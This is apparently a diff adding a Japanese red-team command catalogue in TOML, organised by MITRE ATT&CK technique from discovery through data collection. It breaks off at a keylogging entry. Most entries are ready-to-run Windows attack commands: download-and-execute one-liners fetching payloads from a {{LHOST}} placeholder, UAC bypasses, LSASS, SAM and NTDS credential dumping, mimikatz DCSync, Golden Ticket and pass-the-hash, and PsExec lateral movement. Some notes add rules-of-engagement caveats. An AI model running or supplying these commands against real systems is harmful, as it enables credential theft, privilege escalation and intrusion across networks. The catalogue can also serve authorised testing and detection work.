+text = "net group /domain"
+[[entries.samples]]
+type = "note"
+id = "10-12"
+label = "ドメイングループ探索の前提"
+text = "ドメイン参加ホストと認証済みドメインアカウントが必要で、net group /domainはDCへの問い合わせを行う。RSATのGet-ADGroupやLDAPクエリではグループ種別・メンバー数・入れ子関係も取得できる。収集したグループ情報は権限整理に使い、認証情報は保存しない。"
+
+[[entries]]
+phase = 10
+technique = "T1082"
+technique_name = "System Information Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-13"
+label = "systeminfo（ファイル保存）"
+text = "systeminfo > %TEMP%\\si.txt"
+[[entries.samples]]
+type = "cmd"
+id = "10-14"
+label = "OS情報をCIMで取得"
+text = "powershell.exe -nop -c \"Get-CimInstance Win32_OperatingSystem | Select-Object Caption,Version,BuildNumber\""
+[[entries.samples]]
+type = "cmd"
+id = "10-15"
+label = "Get-ComputerInfoで詳細取得"
+text = "powershell.exe -nop -c \"Get-ComputerInfo | Select-Object OsName,OsVersion,OsHardwareFamily\""
+
+[[entries]]
+phase = 10
+technique = "T1083"
+technique_name = "File and Directory Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-16"
+label = "dirでユーザーディレクトリ一覧"
+text = "dir /s /b C:\\Users"
+[[entries.samples]]
+type = "cmd"
+id = "10-17"
+label = "Get-ChildItemで再帰一覧"
+text = "powershell.exe -nop -c \"Get-ChildItem C:\\Users -Recurse -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName\""
+
+[[entries]]
+phase = 10
+technique = "T1087"
+technique_name = "Account Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-18"
+label = "ローカルアカウント一覧"
+text = "net user"
+[[entries.samples]]
+type = "cmd"
+id = "10-19"
+label = "ローカル管理者グループ一覧"
+text = "net localgroup administrators"
+[[entries.samples]]
+type = "cmd"
+id = "10-20"
+label = "ドメイン管理者グループ確認（ドメイン前提）"
+text = "net group \"Domain Admins\" /domain"
+
+[[entries]]
+phase = 10
+technique = "T1087.002"
+technique_name = "Domain Account"
+[[entries.samples]]
+type = "cmd"
+id = "10-21"
+label = "ドメインユーザー一覧"
+text = "net user /domain"
+[[entries.samples]]
+type = "cmd"
+id = "10-22"
+label = "【要確認】ドメインアカウント属性の取得"
+text = "powershell.exe -nop -c \"Get-ADUser -Filter * -Properties LockedOut,LastLogonDate | Select-Object SamAccountName,LockedOut,LastLogonDate\""
+
+[[entries]]
+phase = 10
+technique = "T1135"
+technique_name = "Network Share Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-23"
+label = "ローカル共有の一覧"
+text = "net share"
+[[entries.samples]]
+type = "cmd"
+id = "10-24"
+label = "リモートホストの共有一覧"
+text = "net view \\\\{{RHOST}}"
+
+[[entries]]
+phase = 10
+technique = "T1217"
+technique_name = "Browser Information Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-25"
+label = "ブラウザー履歴・保存ファイルの探索"
+text = "powershell.exe -nop -c \"Get-ChildItem \\\"$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\\" -Recurse -Include History,Bookmarks,'Login Data' -ErrorAction SilentlyContinue | Select-Object -ExpandProperty FullName\""
+
+[[entries]]
+phase = 10
+technique = "T1482"
+technique_name = "Domain Trust Discovery"
+[[entries.samples]]
+type = "cmd"
+id = "10-26"
+label = "ドメイントラスト一覧をnltestで確認"
+text = "nltest /domain_trusts"
+[[entries.samples]]
+type = "cmd"
+id = "10-27"
+label = "【要確認】ADトラスト情報の取得"
+text = "powershell.exe -nop -c \"Get-ADTrust -Filter * | Select-Object Name,Direction,TrustType\""
+
+[[entries]]
+phase = 11
+technique = "T1068"
+technique_name = "Exploitation for Privilege Escalation"
+[[entries.samples]]
+type = "note"
+id = "11-01"
+label = "【ROE必須】カーネルExploitの前提"
+text = "カーネルドライバーやOSコンポーネントの既知脆弱性を用いた権限昇格シナリオ。対象ビルド・パッチ・アーキテクチャを確認し、検証環境でのみ実施する。Exploitコードは環境依存のため本データには含めない。"
+
+[[entries]]
+phase = 11
+technique = "T1134"
+technique_name = "Access Token Manipulation"
+[[entries.samples]]
+type = "cmd"
+id = "11-02"
+label = "【要確認】トークン操作に必要な特権確認"
+text = "whoami /priv"
+[[entries.samples]]
+type = "note"
+id = "11-03"
+label = "【高リスク】アクセストークン操作の前提"
+text = "トークンの複製・偽装・窃取には管理者権限やSeDebugPrivilege/SeImpersonatePrivilegeが必要で、EDRで高検知となる。検証では許可されたホストとプロセスに限定し、取得・複製したトークンは保存せず、作業後は昇格プロセスを終了して状態を確認する。"
+
+[[entries]]
+phase = 11
+technique = "T1548.002"
+technique_name = "Bypass User Account Control"
+[[entries.samples]]
+type = "note"
+id = "11-04"
+label = "【高リスク】fodhelper UAC回避"
+text = "HKCUにms-settingsのcommandとDelegateExecuteを設定し、fodhelper.exeから昇格実行させる。Windows PowerShellでの例:\nreg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /ve /d \"C:\\Windows\\Temp\\product.exe\" /f\nreg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f\n%windir%\\System32\\fodhelper.exe\nビルドにより必要なレジストリ値が異なるため要検証。検証後はHKCU\\Software\\Classes\\ms-settingsを削除する。"
+[[entries.samples]]
+type = "note"
+id = "11-05"
+label = "【高リスク】computerdefaults UAC回避"
+text = "HKCUにms-settingsのcommandとDelegateExecuteを設定し、computerdefaults.exeから昇格実行させる。例:\nreg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /ve /d \"C:\\Windows\\Temp\\product.exe\" /f\nreg add \"HKCU\\Software\\Classes\\ms-settings\\shell\\open\\command\" /v DelegateExecute /t REG_SZ /d \"\" /f\n%windir%\\System32\\computerdefaults.exe\n環境により起動しない場合がある。検証後はHKCU\\Software\\Classes\\ms-settingsを削除する。"
+[[entries.samples]]
+type = "note"
+id = "11-06"
+label = "【高リスク】AlwaysInstallElevated確認と実行"
+text = "AlwaysInstallElevatedはHKLMとHKCUの両方のポリシーが1の場合のみ有効になる。両方を確認してからmsiexecを実行する:\nreg query \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\" /v AlwaysInstallElevated\nreg query \"HKCU\\SOFTWARE\\Policies\\Microsoft\\Windows\\Installer\" /v AlwaysInstallElevated\nmsiexec /quiet /qn /i %TEMP%\\product.msi\n%TEMP%\\product.msi が存在すること。検証後は設定変更を元に戻す。"
+
+[[entries]]
+phase = 11
+technique = "T1574.001"
+technique_name = "DLL"
+[[entries.samples]]
+type = "cmd"
+id = "11-07"
+label = "実行中プロセスの読込DLL確認"
+text = "powershell.exe -nop -c \"Get-Process -Id $PID | Select-Object -ExpandProperty Modules | Select-Object ModuleName,FileName | Format-Table -AutoSize\""
+[[entries.samples]]
+type = "note"
+id = "11-08"
+label = "【高リスク】DLLサーチオーダー乗っ取り"
+text = "アプリケーションのDLL検索順序（アプリケーションディレクトリ、システムディレクトリ、PATH等）を確認し、書き込み可能なディレクトリに正規DLLと同名のDLLを配置して読み込ませる。署名検証やプロセス起動障害のリスクがあるため、隔離環境と許可された機能で検証し、配置したDLLは速やかに削除する。"
+
+[[entries]]
+phase = 11
+technique = "T1574.008"
+technique_name = "Path Interception by Search Order Hijacking"
+[[entries.samples]]
+type = "cmd"
+id = "11-09"
+label = "検索順序での実行ファイル解決先確認"
+text = "where.exe product.exe"
+[[entries.samples]]
+type = "note"
+id = "11-10"
+label = "【高リスク】検索順序によるパス乗っ取り"
+text = "呼び出し元がフルパスを指定せずに実行するプログラムについて、検索順序上で書き込み可能なディレクトリが先に評価されるかを確認する。正規ツールと同名の実行ファイルを配置する検証は、対象プロセスの再起動とロールバック手順をROEで確認してから行う。"
+
+[[entries]]
+phase = 11
+technique = "T1574.009"
+technique_name = "Path Interception by Unquoted Path"
+[[entries.samples]]
+type = "cmd"
+id = "11-11"
+label = "【要確認】サービスのImagePath確認"
+text = "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\ProductSync\" /v ImagePath"
+[[entries.samples]]
+type = "cmd"
+id = "11-12"
+label = "サービスのImagePath一覧（CIM）"
+text = "powershell.exe -nop -c \"Get-CimInstance Win32_Service | Select-Object Name,PathName\""
+[[entries.samples]]
+type = "note"
+id = "11-13"
+label = "【高リスク】非引用パス乗っ取りの前提"
+text = "ImagePathに空白を含むパスが引用符で囲まれていない場合、OSは空白区切りの上半分を実行ファイルと解釈し、残りを引数として扱う。書き込み可能な中間ディレクトリに同名の実行ファイルを置けるか確認し、サービス再起動と復元手順を事前に決めてから検証する。"
+
+[[entries]]
+phase = 11
+technique = "T1574.010"
+technique_name = "Services File Permissions Weakness"
+[[entries.samples]]
+type = "cmd"
+id = "11-14"
+label = "【要確認】サービス実行ファイルのACL確認"
+text = "icacls.exe C:\\ProgramData\\ProductSync\\product.exe"
+[[entries.samples]]
+type = "note"
+id = "11-15"
+label = "【高リスク】サービスファイルの書換え前提"
+text = "サービスが実行するファイルやディレクトリに標準ユーザーやサービスアカウントの書き込み権限がある場合、正規の実行ファイルを置き換えて権限昇格できる。icaclsでACLと継承設定を確認し、書き換えは許可された検証用サービスのみで行う。検証後は元のファイルへ戻し、ACLを確認する。"
+
+[[entries]]
+phase = 11
+technique = "T1574.011"
+technique_name = "Services Registry Permissions Weakness"
+[[entries.samples]]
+type = "cmd"
+id = "11-16"
+label = "サービスレジストリキーの参照"
+text = "reg query \"HKLM\\SYSTEM\\CurrentControlSet\\Services\\ProductSync\""
+[[entries.samples]]
+type = "cmd"
+id = "11-17"
+label = "サービスキーACLの確認"
+text = "powershell.exe -nop -c \"Get-Acl 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\ProductSync' | Format-List\""
+[[entries.samples]]
+type = "note"
+id = "11-18"
+label = "【高リスク】サービスレジストリ権限の悪用"
+text = "サービスキーのACLが緩いと、ImagePathやFailureCommand等の値の書き換えによりサービス実行時の権限を奪える。レジストリ権限はアクセス制御リストで確認し、変更は検証用サービスに限定する。検証後は元の値へ復元し、サービス状態とイベントログを確認する。"
+
+[[entries]]
+phase = 12
+technique = "T1055"
+technique_name = "Process Injection"
+[[entries.samples]]
+type = "note"
+id = "12-01"
+label = "【高リスク】プロセスインジェクション（ツール依存）"
+text = "CreateRemoteThread / APCインジェクション / Early Bird等の実装はツール依存で、単一の標準コマンドはない。対象プロセスの権限・アーキテクチャ・EDR検知を確認し、検証では使用ツール名と引数を記録する。"
+
+[[entries]]
+phase = 12
+technique = "T1059.001"
+technique_name = "PowerShell"
+[[entries.samples]]
+type = "cmd"
+id = "12-02"
+label = "URLからスクリプトをダウンロード実行"
+text = "powershell.exe -nop -c \"IEX (New-Object Net.WebClient).DownloadString('http://{{LHOST}}:{{LPORT}}/task.ps1')\""
+[[entries.samples]]
+type = "cmd"
+id = "12-03"
+label = "ExecutionPolicyを回避してスクリプト実行"
+text = "powershell.exe -NoProfile -ExecutionPolicy Bypass -File C:\\Windows\\Temp\\task.ps1"
+[[entries.samples]]
+type = "note"
+id = "12-04"
+label = "【非推奨】PowerShell 2.0ダウングレード"
+text = "powershell.exe -Version 2 で旧エンジンを起動する手法。Windows 11/Server 2025ではPowerShell 2.0エンジンが既定で無効・削除されており利用できない。検証では機能の有無を確認し、現行の代替手法を検討する。"
+[[entries.samples]]
+type = "note"
+id = "12-05"
+label = "【高リスク】AMSIバイパス検証"
+text = "AMSIはスクリプト内容を実行前に検査する仕組み。バイパスはAMSIプロバイダーの無効化やメモリパッチ等の手法があるが、Defender/EDRで高検知となる。検証では検知有無の確認に留め、具体的なバイパスコードは環境・製品依存のため本データには含めない。"
+
+[[entries]]
+phase = 12
+technique = "T1059.003"
+technique_name = "Windows Command Shell"
+[[entries.samples]]
+type = "cmd"
+id = "12-06"
+label = "配置済み実行ファイルの起動"
+text = "cmd.exe /c \"%TEMP%\\product.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "12-07"
+label = "バッチファイルの起動"
+text = "cmd.exe /c \"%TEMP%\\run.bat\""
+[[entries.samples]]
+type = "cmd"
+id = "12-08"
+label = "ダウンロードと実行の連鎖"
+text = "cmd.exe /c \"curl.exe -sSL -o %TEMP%\\product.exe http://{{LHOST}}:{{LPORT}}/product.exe && %TEMP%\\product.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "12-09"
+label = "バックグラウンドで起動"
+text = "cmd.exe /c start /b \"\" \"%TEMP%\\product.exe\""
+
+[[entries]]
+phase = 12
+technique = "T1127.001"
+technique_name = "MSBuild"
+[[entries.samples]]
+type = "cmd"
+id = "12-10"
+label = "MSBuildでプロジェクトを実行"
+text = "msbuild.exe C:\\Windows\\Temp\\product.proj"
+
+[[entries]]
+phase = 12
+technique = "T1202"
+technique_name = "Indirect Command Execution"
+[[entries.samples]]
+type = "cmd"
+id = "12-11"
+label = "forfilesで@pathを使って実行"
+text = "forfiles /p \"%TEMP%\" /m product.exe /c \"cmd /c @path\""
+[[entries.samples]]
+type = "note"
+id = "12-12"
+label = "【要確認】pcalua経由の実行"
+text = "pcalua.exeはProgram Compatibility Assistantの旧コンポーネントで、環境により存在しない（標準はSystem32配下）。存在確認後、pcalua.exe -a %TEMP%\\product.exe で起動を試す。Windows 10/11では機能更新で挙動が変わるため要検証。"
+
+[[entries]]
+phase = 12
+technique = "T1218.004"
+technique_name = "InstallUtil"
+[[entries.samples]]
+type = "cmd"
+id = "12-13"
+label = "InstallUtilで.NETアセンブリを実行"
+text = "InstallUtil.exe %TEMP%\\product.exe"
+
+[[entries]]
+phase = 12
+technique = "T1218.005"
+technique_name = "Mshta"
+[[entries.samples]]
+type = "cmd"
+id = "12-14"
+label = "【非推奨】mshtaでリモートHTAを実行"
+text = "mshta.exe http://{{LHOST}}:{{LPORT}}/page.hta"
+
+[[entries]]
+phase = 12
+technique = "T1218.007"
+technique_name = "Msiexec"
+[[entries.samples]]
+type = "cmd"
+id = "12-15"
+label = "msiexecでリモートMSIを実行"
+text = "msiexec.exe /quiet /qn /i http://{{LHOST}}:{{LPORT}}/product.msi"
+
+[[entries]]
+phase = 12
+technique = "T1218.010"
+technique_name = "Regsvr32"
+[[entries.samples]]
+type = "cmd"
+id = "12-16"
+label = "【非推奨】regsvr32 Squiblydoo"
+text = "regsvr32.exe /s /n /u /i:http://{{LHOST}}:{{LPORT}}/task.sct scrobj.dll"
+
+[[entries]]
+phase = 12
+technique = "T1218.011"
+technique_name = "Rundll32"
+[[entries.samples]]
+type = "cmd"
+id = "12-17"
+label = "【非推奨】rundll32でJavaScript実行"
+text = "rundll32.exe javascript:\"\\..\\mshtml,RunHTMLApplication \";new ActiveXObject(\"WScript.Shell\").Run(\"cmd.exe /c %TEMP%\\\\product.exe\")"
+
+[[entries]]
+phase = 13
+technique = "T1003.001"
+technique_name = "LSASS Memory"
+[[entries.samples]]
+type = "cmd"
+id = "13-01"
+label = "【高リスク】comsvcsでLSASSダンプ"
+text = "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump {{PID}} C:\\Temp\\lsass.dmp full"
+[[entries.samples]]
+type = "cmd"
+id = "13-02"
+label = "【高リスク】procdumpでLSASSダンプ"
+text = "procdump.exe -ma lsass.exe C:\\Temp\\lsass.dmp"
+[[entries.samples]]
+type = "note"
+id = "13-03"
+label = "【ROE必須】LSASSダンプの前提と取扱い"
+text = "LSASSダンプには管理者権限とSeDebugPrivilegeが必要で、EDR/Defenderで高検知となる。取得したダンプは資格情報を含むため暗号化して保管し、検証後は速やかに削除する。C:\\Tempが存在することを事前に確認する。"
+
+[[entries]]
+phase = 13
+technique = "T1003.002"
+technique_name = "Security Account Manager"
+[[entries.samples]]
+type = "cmd"
+id = "13-04"
+label = "【高リスク】SAMハイブを保存"
+text = "reg save HKLM\\SAM C:\\Temp\\sam.hive"
+[[entries.samples]]
+type = "cmd"
+id = "13-05"
+label = "【高リスク】SYSTEMハイブを保存（解析用）"
+text = "reg save HKLM\\SYSTEM C:\\Temp\\system.hive"
+
+[[entries]]
+phase = 13
+technique = "T1003.003"
+technique_name = "NTDS"
+[[entries.samples]]
+type = "note"
+id = "13-06"
+label = "【高リスク】VSSでNTDS.ditを取得"
+text = "DC上で管理者として実行する。VSSでシャドウコピーを作成し、デバイスパスを確認してNTDS.ditとSYSTEMハイブをコピーする:\nvssadmin create shadow /for=C:\nvssadmin list shadows\ncopy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopyN\\Windows\\NTDS\\NTDS.dit C:\\Temp\\NTDS.dit\ncopy \\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopyN\\Windows\\System32\\config\\SYSTEM C:\\Temp\\SYSTEM.hive\nvssadmin delete shadows /shadow={ID} /quiet\n影コピーIDはlist shadowsの結果に置き換える。検証後はコピーと影コピーを削除する。"
+
+[[entries]]
+phase = 13
+technique = "T1003.006"
+technique_name = "DCSync"
+[[entries.samples]]
+type = "cmd"
+id = "13-07"
+label = "【高リスク】mimikatzでDCSync実行"
+text = "mimikatz.exe \"lsadump::dcsync /domain:{{DOMAIN}} /user:{{USER}}\""
+[[entries.samples]]
+type = "note"
+id = "13-08"
+label = "【ROE必須】DCSyncの前提と影響"
+text = "DCSyncはDRS（Directory Replication Service）のレプリケーション権限が必要で、Domain Admin等またはGetNCChanges権限を委任されたアカウントが対象になる。DCの負荷と認証ログ（4662等）への影響を確認し、ROEで対象ドメインとアカウントを限定する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。"
+
+[[entries]]
+phase = 13
+technique = "T1552.001"
+technique_name = "Credentials In Files"
+[[entries.samples]]
+type = "cmd"
+id = "13-09"
+label = "【要確認】Web設定ファイルのパスワード検索"
+text = "findstr /s /i /m \"password\" C:\\inetpub\\wwwroot\\*.config"
+[[entries.samples]]
+type = "note"
+id = "13-10"
+label = "【高リスク】ファイル内資格情報の探索"
+text = "構成ファイル・スクリプト・展開パッケージ・unattend.xml等に平文のパスワードや接続文字列が残っている場合がある。探索範囲をROEで許可されたディレクトリに限定し、見つけた資格情報はテキストへ転記せず、検証後に変更と棚卸しを推奨する。"
+
+[[entries]]
+phase = 13
+technique = "T1552.006"
+technique_name = "Group Policy Preferences"
+[[entries.samples]]
+type = "cmd"
+id = "13-11"
+label = "【高リスク】【要確認】SYSVOLのcpassword検索"
+text = "findstr /s /i /m \"cpassword\" \\\\{{RHOST}}\\SYSVOL\\*.xml"
+[[entries.samples]]
+type = "note"
+id = "13-12"
+label = "【ROE必須】GPP cpassword探索の前提"
+text = "グループポリシー設定（GPP）のcpasswordはSYSVOL上のXML（Groups.xml等）に保存され、既知のAES鍵で復号可能な場合がある。読み取りは許可されたDCと共有に限定し、取得したXMLは資格情報を含むため検査後に削除する。MS14-025以降は未設定が原則だが、移行環境では残存を確認する。"
+
+[[entries]]
+phase = 13
+technique = "T1555.003"
+technique_name = "Credentials from Web Browsers"
+[[entries.samples]]
+type = "note"
+id = "13-13"
+label = "ブラウザ資格情報の取得手順（ROE確認）"
+text = "ブラウザ保存資格情報は対象ブラウザ・プロファイル・OS権限の前提を確認し、ROEで許可された範囲で取得手順を定める。取得した複製は用途を限定して管理し、作業終了後は速やかに削除する。"
+
+[[entries]]
+phase = 13
+technique = "T1555.004"
+technique_name = "Windows Credential Manager"
+[[entries.samples]]
+type = "cmd"
+id = "13-14"
+label = "保存済み資格情報の一覧（cmdkey）"
+text = "cmdkey /list"
+
+[[entries]]
+phase = 13
+technique = "T1558.001"
+technique_name = "Golden Ticket"
+[[entries.samples]]
+type = "cmd"
+id = "13-15"
+label = "【高リスク】Golden Ticket発行（置換必須）"
+text = "mimikatz.exe \"kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /krbtgt:<KRBTGT_NTLM> /id:500 /ptt\" \"exit\""
+
+[[entries]]
+phase = 13
+technique = "T1558.002"
+technique_name = "Silver Ticket"
+[[entries.samples]]
+type = "cmd"
+id = "13-16"
+label = "【高リスク】Silver Ticket発行（置換必須）"
+text = "mimikatz.exe \"kerberos::golden /user:administrator /domain:{{DOMAIN}} /sid:<DOMAIN_SID> /rc4:<SERVICE_NTLM> /target:{{RHOST}} /service:cifs /ptt\" \"exit\""
+
+[[entries]]
+phase = 13
+technique = "T1558.003"
+technique_name = "Kerberoasting"
+[[entries.samples]]
+type = "cmd"
+id = "13-17"
+label = "【高リスク】SPN設定アカウントの列挙"
+text = "powershell.exe -nop -c \"Get-ADUser -LDAPFilter '(servicePrincipalName=*)' -Properties ServicePrincipalName | Select-Object Name,ServicePrincipalName\""
+[[entries.samples]]
+type = "note"
+id = "13-18"
+label = "【ROE必須】Kerberoastingの前提と検知"
+text = "KerberoastingはSPNを持つサービスアカウントのTGS-REPを取得し、オフラインでパスワード解析を試みる。対象DC・アカウント・解析範囲をROEで限定し、TGS要求（4769等）の急増とRC4利用が検知されることを確認する。解析結果の資格情報は保存せず、検証後はパスワード変更を推奨する。"
+
+[[entries]]
+phase = 13
+technique = "T1558.004"
+technique_name = "AS-REP Roasting"
+[[entries.samples]]
+type = "cmd"
+id = "13-19"
+label = "【高リスク】事前認証無効アカウントの列挙"
+text = "powershell.exe -nop -c \"Get-ADUser -LDAPFilter '(&(objectCategory=person)(objectClass=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' -Properties SamAccountName | Select-Object SamAccountName\""
+[[entries.samples]]
+type = "note"
+id = "13-20"
+label = "【ROE必須】AS-REP Roastingの前提と検知"
+text = "AS-REP Roastingは事前認証（Kerberos pre-auth）を無効にしたアカウントへAS-REQを送り、暗号化されたAS-REPをオフライン解析する。対象アカウントとDCをROEで限定し、事前認証無効の設定と4768のログを確認する。取得したハッシュは暗号化保管し、検証後は速やかに削除する。"
+
+[[entries]]
+phase = 14
+technique = "T1021.001"
+technique_name = "Remote Desktop Protocol"
+[[entries.samples]]
+type = "cmd"
+id = "14-01"
+label = "RDPで接続"
+text = "mstsc /v:{{RHOST}}"
+
+[[entries]]
+phase = 14
+technique = "T1021.002"
+technique_name = "SMB/Windows Admin Shares"
+[[entries.samples]]
+type = "cmd"
+id = "14-02"
+label = "IPC$へ接続"
+text = "net use \\\\{{RHOST}}\\IPC$"
+[[entries.samples]]
+type = "cmd"
+id = "14-03"
+label = "管理共有C$へコピー"
+text = "copy /y \"%TEMP%\\product.exe\" \"\\\\{{RHOST}}\\C$\\Windows\\Temp\\product.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "14-04"
+label = "管理共有C$の一覧"
+text = "dir \\\\{{RHOST}}\\C$"
+
+[[entries]]
+phase = 14
+technique = "T1021.003"
+technique_name = "Distributed Component Object Model"
+[[entries.samples]]
+type = "note"
+id = "14-05"
+label = "【高リスク】DCOM経由のリモート実行前提"
+text = "DCOMによるリモート実行はRPC（135番）と動的ポート、管理者権限、DCOMの起動・アクセス許可が必要になる。MMC20.ApplicationやShellWindows等の既存オブジェクトは環境により動作が異なるため、対象OSとサービス起動状態を確認し、ROEで許可されたホストに限定して検証する。"
+[[entries.samples]]
+type = "cmd"
+id = "14-06"
+label = "【要確認】RPCエンドポイントの到達確認"
+text = "powershell.exe -nop -c \"Test-NetConnection -ComputerName {{RHOST}} -Port 135 -InformationLevel Detailed\""
+
+[[entries]]
+phase = 14
+technique = "T1021.004"
+technique_name = "SSH"
+[[entries.samples]]
+type = "cmd"
+id = "14-07"
+label = "OpenSSHでポート指定接続"
+text = "ssh.exe -p {{RPORT}} {{USER}}@{{RHOST}}"
+[[entries.samples]]
+type = "cmd"
+id = "14-08"
+label = "SCPでリモートへファイル転送"
+text = "scp.exe -P {{RPORT}} C:\\Temp\\product.exe {{USER}}@{{RHOST}}:~/"
+
+[[entries]]
+phase = 14
+technique = "T1021.006"
+technique_name = "Windows Remote Management"
+[[entries.samples]]
+type = "cmd"
+id = "14-09"
+label = "Invoke-Commandでリモート実行"
+text = "powershell.exe -nop -c \"Invoke-Command -ComputerName {{RHOST}} -ScriptBlock { hostname }\""
+[[entries.samples]]
+type = "cmd"
+id = "14-10"
+label = "Enter-PSSessionで対話接続"
+text = "Enter-PSSession -ComputerName {{RHOST}}"
+[[entries.samples]]
+type = "note"
+id = "14-11"
+label = "資格情報を指定したInvoke-Command"
+text = "PowerShellで対話的に資格情報を入力してリモート実行する:\n$cred = Get-Credential '{{DOMAIN}}\\{{USER}}'\nInvoke-Command -ComputerName {{RHOST}} -Credential $cred -ScriptBlock { hostname }\nPASSは固定マスクのため、パスワードはGet-Credentialのダイアログで入力し、スクリプトへ平文埋め込みしない。"
+
+[[entries]]
+phase = 14
+technique = "T1047"
+technique_name = "Windows Management Instrumentation"
+[[entries.samples]]
+type = "cmd"
+id = "14-12"
+label = "Invoke-CimMethodでリモート起動"
+text = "powershell.exe -nop -c \"Invoke-CimMethod -ComputerName {{RHOST}} -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd.exe /c C:\\Windows\\Temp\\product.exe'}\""
+[[entries.samples]]
+type = "note"
+id = "14-13"
+label = "Invoke-WmiMethodでリモート起動"
+text = "旧来のWMI（DCOM）経由でリモートプロセスを起動する。Windows PowerShell 5.1での例: Invoke-WmiMethod -ComputerName {{RHOST}} -Class Win32_Process -Name Create -ArgumentList 'cmd.exe /c C:\\Windows\\Temp\\product.exe'。CIM/WinRMが使える環境ではInvoke-CimMethodを優先する。"
+[[entries.samples]]
+type = "note"
+id = "14-14"
+label = "リモートWMIの前提と確認"
+text = "リモートWMIには管理者権限、RPC/DCOM（135番）またはWinRM（5985/5986番）の疎通、ファイアウォール設定が必要。実行後はプロセス起動とWMI-Activityログを確認する。"
+
+[[entries]]
+phase = 14
+technique = "T1550.002"
+technique_name = "Pass the Hash"
+[[entries.samples]]
+type = "note"
+id = "14-15"
+label = "【高リスク】Pass the Hash（置換必須）"
+text = "標準PsExecの-pは平文パスワード用でNTLMハッシュを直接渡せない。Windowsではmimikatzのsekurlsa::pthで認証トークンを注入し、起動した新しいコマンドプロンプトでPsExecを実行する:\nmimikatz.exe \"sekurlsa::pth /user:administrator /domain:{{DOMAIN}} /ntlm:<NTLM_HASH> /run:cmd.exe\" \"exit\"\n（新しいcmd.exeのウィンドウで）psexec.exe \\\\{{RHOST}} cmd.exe\n<NTLM_HASH>は実際の値へ置換が必要。資格情報の取扱いはROEに従い、検証後はログオンセッションを終了する。"
+
+[[entries]]
+phase = 14
+technique = "T1550.003"
+technique_name = "Pass the Ticket"
+[[entries.samples]]
+type = "cmd"
+id = "14-16"
+label = "【高リスク】mimikatzでチケット注入"
+text = "mimikatz.exe \"kerberos::ptt C:\\Temp\\ticket.kirbi\""
+[[entries.samples]]
+type = "note"
+id = "14-17"
+label = "【ROE必須】Pass the Ticketの前提と検知"
+text = "Pass the Ticketは窃取・発行したKerberosチケット（TGT/TGS）を現在のログオンセッションへ注入して別ホストへ認証する。チケットの入手経路と対象サービスをROEで限定し、4624のログオン種別やチケット利用時刻を確認する。注入したチケットは検証後に破棄し、必要に応じてパスワード変更を推奨する。"
+
+[[entries]]
+phase = 14
+technique = "T1569.002"
+technique_name = "Service Execution"
+[[entries.samples]]
+type = "cmd"
+id = "14-18"
+label = "【高リスク】PsExecでリモートコマンド実行"
+text = "psexec.exe \\\\{{RHOST}} cmd.exe"
+[[entries.samples]]
+type = "cmd"
+id = "14-19"
+label = "【高リスク】PsExecでSYSTEM実行"
+text = "psexec.exe \\\\{{RHOST}} -s cmd.exe"
+[[entries.samples]]
+type = "note"
+id = "14-20"
+label = "【高リスク】sc.exeでリモートサービス作成"
+text = "リモートでサービスを作成・開始し、出力を確認後に削除する:\nsc.exe \\\\{{RHOST}} create HTSvc binPath= \"cmd.exe /c whoami > C:\\Windows\\Temp\\o.txt\" start= demand\nsc.exe \\\\{{RHOST}} start HTSvc\nsc.exe \\\\{{RHOST}} delete HTSvc\n管理者権限とリモートRPCの疎通が必要。検証後は必ずサービスを削除する。"
+[[entries.samples]]
+type = "note"
+id = "14-21"
+label = "【高リスク】CS psexec/psexec_psh"
+text = "Cobalt Strikeのpsexec/psexec_pshはサービス経由でBeaconを昇格実行する。psexecは既存管理共有とサービス作成、psexec_pshはサービス実行用のペイロードを生成する。SYSTEM実行となるためROEと検証後のサービス削除を確認する。"
+
+[[entries]]
+phase = 14
+technique = "T1570"
+technique_name = "Lateral Tool Transfer"
+[[entries.samples]]
+type = "cmd"
+id = "14-22"
+label = "管理共有からツールを取得"
+text = "copy /y \"\\\\{{RHOST}}\\C$\\Windows\\Temp\\tool.exe\" \"%TEMP%\\tool.exe\""
+[[entries.samples]]
+type = "cmd"
+id = "14-23"
+label = "robocopyでツールを取得"
+text = "robocopy.exe \\\\{{RHOST}}\\C$\\Windows\\Temp %TEMP% tool.exe /R:1 /W:1"
+
+[[entries]]
+phase = 15
+technique = "T1005"
+technique_name = "Data from Local System"
+[[entries.samples]]
+type = "cmd"
+id = "15-01"
+label = "ローカルデータを収集用に複製"
+text = "robocopy.exe C:\\Temp\\data C:\\Temp\\staging /E /COPY:DAT /R:1 /W:1"
+
+[[entries]]
+phase = 15
+technique = "T1039"
+technique_name = "Data from Network Shared Drive"
+[[entries.samples]]
+type = "cmd"
+id = "15-02"
+label = "共有フォルダの再帰一覧"
+text = "dir /s /b \\\\{{RHOST}}\\share"
+[[entries.samples]]
+type = "cmd"
+id = "15-03"
+label = "共有フォルダから収集用へ複製"
+text = "robocopy.exe \\\\{{RHOST}}\\share C:\\Temp\\share /E /COPY:DAT /R:1 /W:1"
+
+[[entries]]
+phase = 15
+technique = "T1056.001"
+technique_name = "Keylogging"
+[[entries.samples]]
+type = "note"
+id = "15-04"
+label = "【高リスク】キーロガー検証の前提"
